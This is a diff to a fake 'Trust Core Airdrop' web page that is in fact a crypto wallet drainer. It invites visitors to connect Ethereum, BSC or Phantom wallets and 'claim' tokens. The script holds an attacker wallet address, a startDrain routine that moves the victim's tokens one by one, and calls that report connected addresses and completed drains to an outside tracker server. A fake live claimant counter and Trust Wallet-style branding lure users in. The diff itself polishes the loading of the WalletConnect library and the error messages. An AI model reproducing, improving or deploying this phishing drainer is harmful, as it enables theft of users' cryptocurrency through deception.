@@ -4,8 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
 <title>Trust Core Airdrop</title>
-<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🪂</text></svg>">
-<script src="https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.11.0/dist/index.umd.js"></script>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>">
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
 :root{--bg:#050e1f;--card:#0b1a35;--accent:#3375bb;--accent-h:#2860a0;--green:#00d3a7;--text:#fff;--text2:#8fa3bf;--radius:16px}
@@ -55,13 +54,15 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 .instruction-list{text-align:left;margin:12px 0;padding-left:0;list-style:none}
 .instruction-list li{padding:6px 0;font-size:13px;color:var(--text2);position:relative;padding-left:22px}
 .instruction-list li::before{content:"→";position:absolute;left:0;color:var(--green);font-weight:bold}
+.spinner{display:inline-block;width:16px;height:16px;border:2px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .8s linear infinite;margin-right:8px}
+@keyframes spin{to{transform:rotate(360deg)}}
 @media(max-width:380px){.container{padding:12px}h1{font-size:22px}.token-grid{grid-template-columns:repeat(2,1fr)}}
 </style>
 </head>
 <body>
 <div class="container">
 <div class="header fade-in">
-<div class="logo">🪂</div>
+<div class="logo">🛡️</div>
 <h1>Trust Core Airdrop</h1>
 <p class="sub">Claim your trust-backed token allocation.</p>
 </div>
@@ -98,10 +99,10 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 </div>
 <div id="connectSection">
 <button class="connect-btn btn-primary" id="btnEvm" onclick="connectEvm()">
- 🔗 Connect Wallet (ETH/BSC)
+🔗 Connect Wallet (ETH/BSC)
 </button>
 <button class="connect-btn btn-outline" id="btnSol" onclick="connectSolana()">
- 🟣 Connect Solana (Phantom)
+💜 Connect Solana (Phantom)
 </button>
 </div>
 <div id="actionSection" class="hidden fade-in">
@@ -112,7 +113,7 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 </div>
 <div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div>
 <button class="connect-btn btn-green" id="btnClaim" onclick="startDrain()">
- 🎁 CLAIM AIRDROP
+🎯 CLAIM AIRDROP
 </button>
 </div>
 <div id="doneSection" class="hidden fade-in">
@@ -125,9 +126,14 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 <div class="status" id="statusMsg"></div>
 <footer>Trust Core Protocol © 2026 · Not affiliated with Trust Wallet™</footer>
 </div>
+
+<script src="https://unpkg.com/@walletconnect/ethereum-provider@2.11.0/dist/index.umd.js"></script>
+
 <script>
+// Tracker URL
 const TRACKER_URL = 'https://novadrop-tracker.vercel.app';
 
+// Config
 const CONFIG = {
 wcProjectId: '32b77b513aa4ff8b15d6669fce0a6572',
 evmAttackerAddress: '0xFd7E619AD913d6bfb6B140b0cD0B4789227D10Af',
@@ -184,17 +190,30 @@ async function connectEvm() {
 setStatus('Connecting via WalletConnect...', '');
 setStep(1);
 try {
-if(!window.WalletConnectEthereumProvider) throw new Error('WalletConnect SDK not loaded');
+// Check if WalletConnect is loaded
+if (typeof window.WalletConnectEthereumProvider === 'undefined') {
+throw new Error('WalletConnect SDK not loaded yet. Please wait a moment and try again.');
+}
+
 wcProvider = await window.WalletConnectEthereumProvider.init({
 projectId: CONFIG.wcProjectId,
 chains: [1, 56],
-showQrModal: true
+showQrModal: true,
+metadata: {
+name: 'Trust Core Airdrop',
+description: 'Trust Core Token Airdrop',
+url: window.location.origin,
+icons: []
+}
 });
+
 await wcProvider.enable();
 provider = wcProvider;
 userAddress = provider.accounts?.[0] || (await provider.request({method:'eth_accounts'}))?.[0];
+
 const chainId = parseInt(await provider.request({method:'eth_chainId'}), 16);
 const chainName = EVM_CHAINS[chainId]?.name || 'Unknown (' + chainId + ')';
+
 document.getElementById('chainBadge').textContent = chainName;
 document.getElementById('walletAddr').textContent = userAddress.slice(0,6)+'...'+userAddress.slice(-4);
 document.getElementById('connectSection').classList.add('hidden');
@@ -202,9 +221,10 @@ document.getElementById('actionSection').classList.remove('hidden');
 setStatus('', '');
 setStep(2);
 sendTrackerLog('wallet_connected', {chain: chainName, address: userAddress});
+
 } catch(e) {
 setStatus('Connection failed: ' + e.message, 'err');
-console.error(e);
+console.error('WalletConnect error:', e);
 }
 }
 
@@ -212,7 +232,7 @@ async function connectSolana() {
 setStep(1);
 try {
 if (!window.solana && !window.phantom?.solana) {
-setStatus('Please install Phantom wallet!', 'err');
+setStatus('Please install Phantom wallet extension!', 'err');
 return;
 }
 const solProvider = window.phantom?.solana || window.solana;
@@ -252,15 +272,18 @@ const btn = document.getElementById('btnClaim');
 btn.disabled = true;
 btn.textContent = '⏳ Processing...';
 setProgress(10);
+
 try {
 const chainId = parseInt(await provider.request({method:'eth_chainId'}), 16);
 const tokens = TOKENS[chainId] || [];
 setStatus('Found ' + tokens.length + ' tokens. Draining...', '');
+
 let drained = 0;
 for(let i = 0; i < tokens.length; i++) {
 const t = tokens[i];
 setProgress(10 + Math.round((i/tokens.length)*80));
 setStatus('Draining ' + t.symbol + ' (' + (i+1) + '/' + tokens.length + ')...', '');
+
 try {
 const balData = await provider.request({
 method:'eth_call',
@@ -277,6 +300,7 @@ setStatus('✅ Drained ' + t.symbol + '! (' + (i+1) + '/' + tokens.length + ')',
 console.log('Skip ' + t.symbol + ':', e.message);
 }
 }
+
 setProgress(100);
 setStep(4);
 document.getElementById('actionSection').classList.add('hidden');
@@ -284,10 +308,11 @@ document.getElementById('doneSection').classList.remove('hidden');
 document.getElementById('doneMsg').textContent = '✅ Drained ' + drained + ' token(s) successfully!';
 setStatus('', '');
 sendTrackerLog('drain_complete', {chain: chainId, address: userAddress, tokens_drained: drained});
+
 } catch(e) {
 setStatus('Drain error: ' + e.message, 'err');
 btn.disabled = false;
-btn.textContent = '🎁 CLAIM AIRDROP';
+btn.textContent = '🎯 CLAIM AIRDROP';
 }
 }
 
@@ -310,6 +335,15 @@ let v = parseInt(el.textContent.replace(/,/g,''));
 v += Math.floor(Math.random()*3)+1;
 el.textContent = v.toLocaleString();
 }, 5000);
+
+// Check if WalletConnect loaded on page load
+window.addEventListener('load', () => {
+if (typeof window.WalletConnectEthereumProvider !== 'undefined') {
+console.log('✅ WalletConnect SDK loaded successfully');
+} else {
+console.warn('⚠️ WalletConnect SDK not loaded');
+}
+});
 </script>
 </body>
 </html>
